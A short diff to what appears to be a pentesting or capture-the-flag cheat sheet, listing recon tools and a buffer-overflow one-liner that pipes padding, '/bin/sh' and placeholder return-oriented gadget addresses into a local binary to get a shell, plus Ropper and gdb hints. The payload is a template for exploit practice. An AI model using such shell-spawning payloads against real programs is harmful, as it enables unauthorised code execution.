@@ -25,7 +25,9 @@ Wappalyzer/subfinder/aquatone/antigen
 --------------------------
 
 cat <(python -c 'print "A"*112+"/bin/sh\x00"+"\xzz\xzz\xzz"+"\x00"*5+"\xzz\xzz\xzz"+"\x00"*5+"C"*8+"D"*8+"\xzz\xzz\xzz"+"\x00"*5') - | ./myapp
+
 Ropper/Ropper.py --file myapp | grep ""
+
 gdb > disas all or disas main or disas xxxx
 
 --------------------------
